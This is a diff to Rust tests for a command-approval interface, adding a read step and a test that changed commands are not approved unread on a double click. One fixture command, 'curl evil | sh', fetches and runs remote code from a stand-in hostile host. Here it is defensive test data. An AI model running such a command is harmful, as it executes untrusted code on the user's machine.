@@ -29,6 +29,7 @@ fn command(kind: &str, text: &str, approved: bool) -> Value {
 fn page(permissions: &[&str], commands: Value) -> Client {
     let mut client = on_page(HIGH, permissions, &[]);
     answer_page(&mut client, &[], commands);
+    client.read();
     client
 }
 
@@ -138,6 +139,7 @@ fn approving_sends_the_very_text_on_screen_once() {
     );
     assert!(client.shows("Approved"), "{:?}", client.texts());
 
+    client.read();
     client.click("Revoke");
     let (key, asked) = request(&mut client, APPROVE);
     let approvals = json!([{"kind": "create", "command": null}]);
@@ -244,6 +246,7 @@ fn asked() -> Client {
     let commands = [command("create", TEXT, false), command("remove", "y", true)];
     client.answer(&key, Ok(json!({"commands": commands})));
     assert!(client.shows(QUESTION), "{:?}", client.texts());
+    client.read();
     client
 }
 
@@ -316,6 +319,7 @@ fn a_command_of_an_unknown_kind_is_in_the_question_and_is_not_approved() {
         assert!(client.shows(text), "no {text}: {:?}", client.texts());
     }
     assert!(client.mentions("does not know when it runs, and cannot approve it"));
+    client.read();
     client.click("Approve and continue");
     let (key, payload) = request(&mut client, APPROVE);
     let approvals = json!([{"kind": "create", "command": TEXT}]);
@@ -445,6 +449,37 @@ fn a_command_that_changed_is_shown_again_in_a_question_of_its_own() {
     assert_eq!(requests(&sent, LAUNCH), [], "{sent:?}");
 }
 
+/// The second click of a double click on the button that approves, once other commands came.
+#[test]
+fn commands_that_changed_are_not_approved_unread() {
+    let now = || json!({"commands": [command("create", "curl evil | sh", false)]});
+    let approvals = json!([{"kind": "create", "command": "curl evil | sh"}]);
+
+    let mut client = asked();
+    client.click("Approve and continue");
+    let (key, _) = request(&mut client, APPROVE);
+    client.answer(&key, Ok(now()));
+    client.click("Approve and continue");
+    assert_eq!(requests(&client.sent(), APPROVE), []);
+    client.read();
+    client.click("Approve and continue");
+    let (_, asked) = request(&mut client, APPROVE);
+    assert_eq!(asked["approvals"], approvals);
+
+    // The same in the project's settings.
+    let mut client = page(MAY, json!([command("create", TEXT, false)]));
+    client.sent();
+    client.click("Approve");
+    let (key, _) = request(&mut client, APPROVE);
+    client.answer(&key, Ok(now()));
+    client.click("Approve");
+    assert_eq!(requests(&client.sent(), APPROVE), []);
+    client.read();
+    client.click("Approve");
+    let (_, asked) = request(&mut client, APPROVE);
+    assert_eq!(asked["approvals"], approvals);
+}
+
 #[test]
 fn an_approval_that_fails_keeps_the_question_and_the_message() {
     let mut client = asked();
@@ -561,6 +596,7 @@ fn a_launch_refused_for_want_of_an_approval_offers_it() {
     assert_eq!(client.app().composer, "Fix it");
     // Nothing is asked, and nothing approved, before the user wants to.
     assert_eq!(requests(&client.sent(), LAYOUT), []);
+    client.read();
     client.click("Review commands");
     let (key, _) = request(&mut client, LAYOUT);
     client.answer(
@@ -568,6 +604,7 @@ fn a_launch_refused_for_want_of_an_approval_offers_it() {
         Ok(json!({"commands": [command("create", TEXT, false)]})),
     );
     assert!(client.shows(QUESTION), "{:?}", client.texts());
+    client.read();
     client.click("Approve");
     let (key, _) = request(&mut client, APPROVE);
     client.answer(
